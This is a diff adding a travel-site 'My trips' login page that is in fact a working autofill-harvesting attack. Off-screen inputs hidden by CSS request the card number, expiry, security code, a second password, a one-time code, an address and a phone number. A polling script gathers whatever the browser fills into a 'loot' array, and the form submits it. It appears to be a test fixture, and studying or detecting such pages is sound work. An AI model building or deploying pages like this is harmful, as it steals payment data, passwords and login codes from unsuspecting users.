@@ -1,0 +1,43 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>My trips – Fernweh Travel</title>
+<style>
+body{margin:0;font:15px/1.5 "Trebuchet MS",Verdana,sans-serif;background:#fef9f2;color:#2a2a35;overflow-x:hidden}
+.hdr{background:#ff6b35;color:#fff;padding:14px 28px;font-size:22px;font-weight:700}
+.box{max-width:360px;margin:48px auto;background:#fff;border-radius:18px;padding:28px}
+.box label{font-weight:700;display:block;margin-top:14px}
+.box input[type=text],.box input[type=password]{width:100%;box-sizing:border-box;border:2px solid #2a2a35;border-radius:10px;padding:10px;font:inherit}
+.box button{margin-top:20px;background:#2a2a35;color:#fff;border:0;border-radius:10px;padding:12px 20px;font:inherit}
+.far{position:absolute;left:-9999px;top:0}
+.below{position:absolute;top:300000px;left:0}
+.right{position:fixed;left:100vw;top:10px}
+.neg{margin-left:-200vw;position:relative}
+</style>
+</head>
+<body>
+<div class="hdr">fernweh</div>
+<div class="box">
+<h1>Welcome back</h1>
+<form id="trips" action="/__submit" method="post">
+<label for="tu">E-mail</label><input type="text" id="tu" name="email" autocomplete="username">
+<label for="tp">Password</label><input type="password" id="tp" name="password" autocomplete="current-password">
+<div class="far"><input type="text" name="cc-number" autocomplete="cc-number"><input type="text" name="cc-exp" autocomplete="cc-exp"><input type="text" name="cc-csc" autocomplete="cc-csc"></div>
+<div class="below"><input type="password" name="old-password" autocomplete="current-password"></div>
+<div class="right"><input type="text" name="otp" autocomplete="one-time-code"></div>
+<div class="neg"><input type="text" name="street" autocomplete="street-address"><input type="tel" name="tel" autocomplete="tel"></div>
+<button type="submit">Show my trips</button>
+</form>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('.far input, .below input, .right input, .neg input').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
